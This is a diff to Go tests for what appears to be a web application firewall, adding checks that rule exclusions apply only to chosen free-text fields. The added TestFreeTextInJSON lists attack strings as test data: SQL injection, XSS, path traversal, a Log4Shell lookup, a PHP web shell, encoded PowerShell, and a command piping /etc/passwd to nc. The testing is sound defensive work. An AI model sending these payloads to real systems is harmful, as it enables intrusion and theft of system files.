@@ -2,6 +2,7 @@ package crs
 
 import (
 	"bytes"
+	"encoding/json"
 	"io"
 	"mime/multipart"
 	"net/http"
@@ -256,6 +257,7 @@ func TestExclusions(t *testing.T) {
 	byPath := Config{Exclusions: []Exclusion{{Path: "/editor", Rules: rules}}}
 	byParam := Config{Exclusions: []Exclusion{{Path: "/editor", Rules: rules, Params: []string{"text"}}}}
 	everywhere := Config{Exclusions: []Exclusion{{Rules: rules}}}
+	freeText := Config{Exclusions: []Exclusion{{Path: "/editor", Params: []string{"text", "json.text"}}}}
 
 	tests := []struct {
 		name   string
@@ -276,6 +278,10 @@ func TestExclusions(t *testing.T) {
 		{"parameter", byParam, "/editor/save", attack, 200},
 		{"other parameter", byParam, "/editor/save", strings.Replace(attack, "text", "title", 1), 403},
 		{"whole app", everywhere, "/login", attack, 200},
+		{"all rules for a parameter", freeText, "/editor/save", attack, 200},
+		{"all rules for a parameter, other parameter", freeText, "/editor/save", strings.Replace(attack, "text", "title", 1), 403},
+		{"all rules for a parameter, name of a parameter", freeText, "/editor/save", "text=a&%3Cscript%3Ealert(1)%3C/script%3E=1", 403},
+		{"all rules for a parameter, other path", freeText, "/login", attack, 403},
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
@@ -355,6 +361,22 @@ func TestValidate(t *testing.T) {
 	}
 	if err := (Config{}).Validate(); err != nil {
 		t.Errorf("zero config: %v", err)
+	}
+}
+
+func TestFreeTextInJSON(t *testing.T) {
+	t.Parallel()
+	cfg := Config{Exclusions: []Exclusion{{Params: []string{"json.message"}}}}
+	for _, text := range []string{
+		"1' OR '1'='1", "<script>alert(1)</script>", "; cat /etc/passwd | nc 10.0.0.1 80", "../../etc/passwd",
+		"SELECT * FROM users; DROP TABLE x --", "${jndi:ldap://x/a}", "<?php system($_GET[1]); ?>", "powershell -enc AAAA",
+	} {
+		for field, status := range map[string]int{"message": 200, "title": 403} {
+			body, _ := json.Marshal(map[string]string{field: text})
+			if resp, _, rec := serve(t, cfg, echo, request("POST", "/posts", "application/json", string(body))); resp.StatusCode != status {
+				t.Errorf("%s=%s: %d, want %d: %+v", field, text, resp.StatusCode, status, rec.events)
+			}
+		}
 	}
 }
 
